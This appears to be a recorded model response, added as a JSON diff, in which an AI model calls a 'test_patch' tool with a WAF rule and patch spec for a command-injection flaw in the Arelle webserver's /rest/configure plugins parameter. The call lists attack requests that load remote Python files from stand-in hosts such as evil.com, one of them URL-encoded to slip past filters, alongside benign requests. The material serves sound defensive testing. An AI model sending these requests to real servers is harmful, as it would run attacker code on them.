@@ -1,0 +1,119 @@
+{
+ "request_sha256": "11278d7f40c08f57f668b32314f011a527480b0a4be4dd143c1d22f04b0de3f3",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker supplies a URL to a malicious Python file via the plugins query parameter, causing the Arelle webserver to download and execute attacker-controlled code with the server's privileges.",
+          "invariant": "The plugins parameter must only contain local plugin references (filenames relative to plugin directory, optionally prefixed with +, -, ~). Any entry containing a URL scheme (http://, https://, ftp://, etc.) must be rejected.",
+          "attacker_inputs": "GET /rest/configure with plugins query parameter. The code reads it via request.query.plugins in the configure() function. The parameter accepts pipe-separated values; each entry is checked for a URL scheme after stripping leading +, -, ~.",
+          "legitimate_traffic": "Trusted administrators configuring the server with local plugin paths, e.g., /rest/configure?plugins=my_plugin.py|other_plugin.py or /rest/configure?plugins=+my_plugin.py|-old_plugin. No authentication is required (the server is documented as trusted-callers-only).",
+          "surface_scope": "one_route",
+          "methods": [
+           "GET",
+           "HEAD"
+          ],
+          "input_locations": [
+           "query"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The /rest/configure endpoint accepts a plugins query parameter that is passed to the plugin manager. The fix adds _rejectRemotePlugins() which splits the parameter by '|' and rejects any entry matching a URL scheme regex (^[a-zA-Z][a-zA-Z0-9+\\-.]*://). This rule blocks the same attack at the WAF edge by detecting URL schemes in the plugins parameter.",
+           "methods": [
+            "GET",
+            "HEAD"
+           ],
+           "path_match": "route",
+           "path": "/rest/configure",
+           "conditions": [
+            {
+             "target": "ARGS:plugins",
+             "operator": "rx",
+             "value": "[a-zA-Z][a-zA-Z0-9+\\-.]*://",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=http://evil.com/malicious.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=https://attacker.com/payload.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=ftp://internal/file.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=my_plugin.py|http://evil.com/evil.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=+http://evil.com/malicious.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=%68%74%74%70%3A%2F%2Fevil.com%2Fmalicious.py"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=my_plugin.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=my_plugin.py|other_plugin.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=+my_plugin.py|-old_plugin|~reload_plugin"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=../plugins/custom.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?plugins=C:\\Program Files\\Arelle\\plugin\\hello.py"
+          },
+          {
+           "method": "GET",
+           "target": "/rest/configure?proxy=localhost:8080"
+          }
+         ]
+        },
+        "id": "call-42f1f994-aef9-4a24-aa0a-e54b95437120"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 14779,
+   "candidatesTokenCount": 1059,
+   "thoughtsTokenCount": 264
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
